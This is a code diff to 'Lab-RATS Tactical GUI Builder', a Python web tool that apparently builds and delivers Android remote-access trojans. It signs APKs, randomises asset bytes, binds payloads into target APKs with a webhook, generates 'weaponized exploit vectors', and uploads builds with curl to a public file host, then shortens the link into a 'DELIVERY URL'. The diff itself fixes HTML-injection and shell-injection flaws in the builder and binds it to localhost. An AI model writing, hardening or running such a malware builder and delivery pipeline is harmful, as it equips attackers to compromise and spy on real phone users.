@@ -23,12 +23,13 @@ def find_free_port(default_port=8000):
             pass
     try:
         with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as s:
-            s.bind(('', 0))
+            s.bind(('127.0.0.1', 0))
             return s.getsockname()[1]
     except Exception:
         return default_port
 
 PORT = find_free_port(8000)
+BIND_HOST = os.environ.get("LABRATS_BUILDER_HOST", "127.0.0.1")
 SCRIPT_DIR = os.path.dirname(os.path.abspath(__file__))
 PROJECT_DIR = os.path.dirname(SCRIPT_DIR)
 OUTPUT_DIR = os.path.join(SCRIPT_DIR, "output")
@@ -330,6 +331,10 @@ HTML_PAGE = """<!DOCTYPE html>
             document.getElementById('cfg-decoy-choice').value = choice;
         }
 
+        function escHtml(v) {
+            return String(v == null ? '' : v).replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+        }
+
         function runReqsCheck() {
             const tbody = document.getElementById('reqs-table-body');
             tbody.innerHTML = '<tr><td colspan="3" style="color:var(--neon-cyan); text-align:center;">Running system diagnostics...</td></tr>';
@@ -341,9 +346,9 @@ HTML_PAGE = """<!DOCTYPE html>
                     const badgeClass = item.pass ? 'badge-pass' : 'badge-fail';
                     const badgeText = item.pass ? '✓ READY' : '✗ MISSING';
                     html += `<tr>
-                        <td style="color:#fff; font-weight:bold;">${item.name}</td>
+                        <td style="color:#fff; font-weight:bold;">${escHtml(item.name)}</td>
                         <td><span class="status-badge ${badgeClass}">${badgeText}</span></td>
-                        <td style="color:#aaa;">${item.details}</td>
+                        <td style="color:#aaa;">${escHtml(item.details)}</td>
                     </tr>`;
                 }
                 tbody.innerHTML = html;
@@ -408,17 +413,17 @@ HTML_PAGE = """<!DOCTYPE html>
             .then(data => {
                 bar.style.width = '100%';
                 if (data.success) {
-                    term.innerHTML += '> BUILD SUCCESSFUL!\\n> Output Signed APK: ' + data.apkName + '\\n';
+                    term.innerHTML += '> BUILD SUCCESSFUL!\\n> Output Signed APK: ' + escHtml(data.apkName) + '\\n';
                     btn.disabled = false; btn.style.opacity = '1';
                     document.getElementById('dl-btn').href = data.downloadUrl;
                     document.getElementById('dl-btn').innerText = '⬇️ DOWNLOAD SIGNED APK';
                 } else {
-                    term.innerHTML += '> BUILD_FAILED:\\n' + (data.error || 'Unknown error') + '\\n';
+                    term.innerHTML += '> BUILD_FAILED:\\n' + escHtml(data.error || 'Unknown error') + '\\n';
                     btn.disabled = false; btn.style.opacity = '1';
                 }
             })
             .catch(err => {
-                term.innerHTML += '> BUILD_ERROR: Request failed: ' + err + '\\n';
+                term.innerHTML += '> BUILD_ERROR: Request failed: ' + escHtml(err) + '\\n';
                 btn.disabled = false; btn.style.opacity = '1';
             });
 
@@ -460,10 +465,10 @@ HTML_PAGE = """<!DOCTYPE html>
             .then(r => r.json())
             .then(data => {
                 if (data.success) {
-                    term.innerHTML += '> BINDING SUCCESSFUL!\\n> Bound Output APK: ' + data.apkName + '\\n';
+                    term.innerHTML += '> BINDING SUCCESSFUL!\\n> Bound Output APK: ' + escHtml(data.apkName) + '\\n';
                     document.getElementById('dl-btn').href = data.downloadUrl;
                 } else {
-                    term.innerHTML += '> BINDING_FAILED: ' + (data.error || 'Check binder.py dependencies.') + '\\n';
+                    term.innerHTML += '> BINDING_FAILED: ' + escHtml(data.error || 'Check binder.py dependencies.') + '\\n';
                 }
             });
             pollLogs();
@@ -475,7 +480,7 @@ HTML_PAGE = """<!DOCTYPE html>
             const webhook = document.getElementById('cfg-webhook').value;
             const term = document.getElementById('term');
 
-            term.innerHTML = '> GENERATING_WEAPONIZED_EXPLOIT_VECTOR (' + vector + ')...\\n';
+            term.innerHTML = '> GENERATING_WEAPONIZED_EXPLOIT_VECTOR (' + escHtml(vector) + ')...\\n';
             showTab('build', document.querySelectorAll('.tab-btn')[7]);
 
             fetch('/api/generate-exploit', {
@@ -486,9 +491,9 @@ HTML_PAGE = """<!DOCTYPE html>
             .then(r => r.json())
             .then(data => {
                 if (data.success) {
-                    term.innerHTML += '> EXPLOIT GENERATION SUCCESSFUL!\\n> Output Vector File: ' + data.vectorFile + '\\n';
+                    term.innerHTML += '> EXPLOIT GENERATION SUCCESSFUL!\\n> Output Vector File: ' + escHtml(data.vectorFile) + '\\n';
                 } else {
-                    term.innerHTML += '> EXPLOIT_GENERATION_FAILED: ' + (data.error || 'Check Java compiler.') + '\\n';
+                    term.innerHTML += '> EXPLOIT_GENERATION_FAILED: ' + escHtml(data.error || 'Check Java compiler.') + '\\n';
                 }
             });
             pollLogs();
@@ -501,7 +506,7 @@ HTML_PAGE = """<!DOCTYPE html>
             .then(r => r.json())
             .then(data => {
                 if (data.success && data.shortUrl) {
-                    box.innerHTML = 'DELIVERY URL: <a href="' + data.shortUrl + '" target="_blank" style="color:var(--neon-green); font-weight:bold;">' + data.shortUrl + '</a>';
+                    box.innerHTML = 'DELIVERY URL: <a href="' + escHtml(data.shortUrl) + '" target="_blank" style="color:var(--neon-green); font-weight:bold;">' + escHtml(data.shortUrl) + '</a>';
                 } else {
                     box.innerText = 'Cloud Upload Failed: ' + (data.error || 'Network timeout');
                 }
@@ -738,7 +743,7 @@ class BuilderHandler(http.server.SimpleHTTPRequestHandler):
         curl_pass = False
         curl_details = "Not Found (Required for Litterbox Upload)"
         try:
-            p = subprocess.run("curl --version", shell=True, capture_output=True, text=True)
+            p = subprocess.run(["curl", "--version"], capture_output=True, text=True)
             if p.returncode == 0:
                 curl_pass = True
                 curl_details = p.stdout.splitlines()[0] if p.stdout else "cURL Ready"
@@ -842,15 +847,26 @@ class BuilderHandler(http.server.SimpleHTTPRequestHandler):
                 with open(str_xml, "w", encoding="utf-8") as f:
                     f.write(str_content)
 
-            # 4. Keystore Generation if missing
+            # 4. Keystore generation / rotation when the alias or password changes
             ks_path = os.path.join(PROJECT_DIR, "lab-rats-keystore.jks")
-            if not os.path.exists(ks_path):
-                ks_cmd = ["keytool", "-genkeypair", "-alias", alias, "-keyalg", "RSA", "-keysize", "2048", "-validity", "9125", "-keystore", ks_path, "-storepass", keystore_pass, "-keypass", keystore_pass, "-dname", "CN=LabRATS, O=LabRATS, C=US"]
-                subprocess.run(ks_cmd, capture_output=True)
-
-                ks_props = os.path.join(PROJECT_DIR, "keystore.properties")
-                with open(ks_props, "w", encoding="utf-8") as f:
-                    f.write(f"storeFile=lab-rats-keystore.jks\nstorePassword={keystore_pass}\nkeyAlias={alias}\nkeyPassword={keystore_pass}\n")
+            ks_props = os.path.join(PROJECT_DIR, "keystore.properties")
+            ks_content = f"storeFile=lab-rats-keystore.jks\nstorePassword={keystore_pass}\nkeyAlias={alias}\nkeyPassword={keystore_pass}\n"
+            regenerate_ks = not os.path.exists(ks_path)
+            if os.path.exists(ks_props):
+                with open(ks_props, "r", encoding="utf-8", errors="ignore") as f:
+                    regenerate_ks = regenerate_ks or (f.read().strip() != ks_content.strip())
+            if regenerate_ks and os.path.exists(ks_path):
+                os.remove(ks_path)
+            if regenerate_ks:
+                ks_cmd = ["keytool", "-genkeypair", "-alias", alias, "-keyalg", "RSA", "-keysize", "2048",
+                          "-validity", "9125", "-keystore", ks_path,
+                          "-storepass", keystore_pass, "-keypass", keystore_pass,
+                          "-dname", "CN=LabRATS, O=LabRATS, C=US"]
+                ks_proc = subprocess.run(ks_cmd, capture_output=True, text=True)
+                if ks_proc.returncode != 0:
+                    return {"success": False, "error": "Keystore generation failed: " + (ks_proc.stderr or ks_proc.stdout)}
+            with open(ks_props, "w", encoding="utf-8") as f:
+                f.write(ks_content)
 
             # 5. Asset Metadata Entropy Randomization
             sys_asset_dir = os.path.join(PROJECT_DIR, "app", "src", "main", "assets", "sys")
@@ -860,14 +876,18 @@ class BuilderHandler(http.server.SimpleHTTPRequestHandler):
                 with open(os.path.join(sys_asset_dir, f"metadata_{i}.dat"), "wb") as f:
                     f.write(rand_bytes)
 
-            # 6. Execute Gradle Build
+            # 6. Execute Gradle Build (argv list, no shell interpolation)
             if sys.platform == "win32":
-                gradle_cmd = f'cd /d "{PROJECT_DIR}" && gradlew.bat assembleRelease --parallel'
+                gradle_exe = os.path.join(PROJECT_DIR, "gradlew.bat")
             else:
-                gradle_cmd = f'cd "{PROJECT_DIR}" && chmod +x gradlew && ./gradlew assembleRelease --parallel'
+                gradle_exe = os.path.join(PROJECT_DIR, "gradlew")
+                try:
+                    os.chmod(gradle_exe, os.stat(gradle_exe).st_mode | 0o111)
+                except OSError:
+                    pass
 
             with open(LOG_FILE, "w", encoding="utf-8") as f_log:
-                proc = subprocess.Popen(gradle_cmd, shell=True, stdout=f_log, stderr=subprocess.STDOUT)
+                proc = subprocess.Popen([gradle_exe, "assembleRelease", "--parallel"], cwd=PROJECT_DIR, stdout=f_log, stderr=subprocess.STDOUT)
                 proc.wait()
 
             build_apk = os.path.join(PROJECT_DIR, "app", "build", "outputs", "apk", "release", "app-release.apk")
@@ -902,12 +922,12 @@ class BuilderHandler(http.server.SimpleHTTPRequestHandler):
             return {"success": False, "error": "Target APK required"}
 
         binder_script = os.path.join(SCRIPT_DIR, "binder.py")
-        cmd = f'python3 "{binder_script}" -t "{target_apk}"'
+        binder_cmd = [sys.executable, binder_script, "-t", target_apk]
         if webhook:
-            cmd += f' -u "{webhook}"'
+            binder_cmd += ["-u", webhook]
 
         with open(LOG_FILE, "w", encoding="utf-8") as f_log:
-            proc = subprocess.Popen(cmd, shell=True, stdout=f_log, stderr=subprocess.STDOUT)
+            proc = subprocess.Popen(binder_cmd, stdout=f_log, stderr=subprocess.STDOUT)
             proc.wait()
 
         bound_output = os.path.join(SCRIPT_DIR, "bind_output")
@@ -937,13 +957,14 @@ class BuilderHandler(http.server.SimpleHTTPRequestHandler):
         temp_bin = os.path.join(SCRIPT_DIR, "bin")
         os.makedirs(temp_bin, exist_ok=True)
 
-        compile_cmd = f'javac -sourcepath "{os.path.join(PROJECT_DIR, "app", "src", "main", "java")}" -d "{temp_bin}" "{exploit_src}"'
-        proc1 = subprocess.run(compile_cmd, shell=True, capture_output=True, text=True)
+        java_src_dir = os.path.join(PROJECT_DIR, "app", "src", "main", "java")
+        compile_cmd = ["javac", "-sourcepath", java_src_dir, "-d", temp_bin, exploit_src]
+        proc1 = subprocess.run(compile_cmd, capture_output=True, text=True)
         if proc1.returncode != 0:
             return {"success": False, "error": "ExploitLab compilation error: " + proc1.stderr}
 
-        exec_cmd = f'cd "{OUTPUT_DIR}" && java -cp "{temp_bin}" com.labs.labrats.exploits.ExploitLab "{vector}" "{webhook}" "{param}"'
-        proc2 = subprocess.run(exec_cmd, shell=True, capture_output=True, text=True)
+        exec_cmd = ["java", "-cp", temp_bin, "com.labs.labrats.exploits.ExploitLab", vector, webhook, param]
+        proc2 = subprocess.run(exec_cmd, cwd=OUTPUT_DIR, capture_output=True, text=True)
 
         if os.path.exists(OUTPUT_DIR):
             files = [f for f in os.listdir(OUTPUT_DIR) if f != "app-release-signed.apk"]
@@ -968,12 +989,16 @@ class BuilderHandler(http.server.SimpleHTTPRequestHandler):
             return {"success": False, "error": "No compiled APK found in output folder."}
 
         try:
-            curl_cmd = f'curl -sS --connect-timeout 5 --max-time 20 -F "reqtype=fileupload" -F "time=72h" -F "fileToUpload=@{target_apk}" https://litterbox.catbox.moe/resources/internals/api.php'
-            proc = subprocess.run(curl_cmd, shell=True, capture_output=True, text=True)
+            curl_cmd = ["curl", "-sS", "--connect-timeout", "5", "--max-time", "20",
+                        "-F", "reqtype=fileupload", "-F", "time=72h",
+                        "-F", "fileToUpload=@" + target_apk,
+                        "https://litterbox.catbox.moe/resources/internals/api.php"]
+            proc = subprocess.run(curl_cmd, capture_output=True, text=True)
             raw_url = proc.stdout.strip()
-            if raw_url.startswith("http"):
-                short_cmd = f'curl -s --connect-timeout 5 "https://is.gd/create.php?format=simple&url={raw_url}"'
-                proc2 = subprocess.run(short_cmd, shell=True, capture_output=True, text=True)
+            if raw_url.startswith("http") and " " not in raw_url:
+                short_cmd = ["curl", "-s", "--connect-timeout", "5",
+                             "https://is.gd/create.php?format=simple&url=" + raw_url]
+                proc2 = subprocess.run(short_cmd, capture_output=True, text=True)
                 short_url = proc2.stdout.strip()
                 if short_url.startswith("http"):
                     return {"success": True, "shortUrl": short_url, "rawUrl": raw_url}
@@ -997,7 +1022,7 @@ def launch_browser():
 if __name__ == "__main__":
     print(f"[*] Starting Lab-RATS Tactical GUI Builder on http://localhost:{PORT}")
     threading.Thread(target=launch_browser, daemon=True).start()
-    server = socketserver.TCPServer(("", PORT), BuilderHandler)
+    server = socketserver.TCPServer((BIND_HOST, PORT), BuilderHandler)
     try:
         server.serve_forever()
     except KeyboardInterrupt:
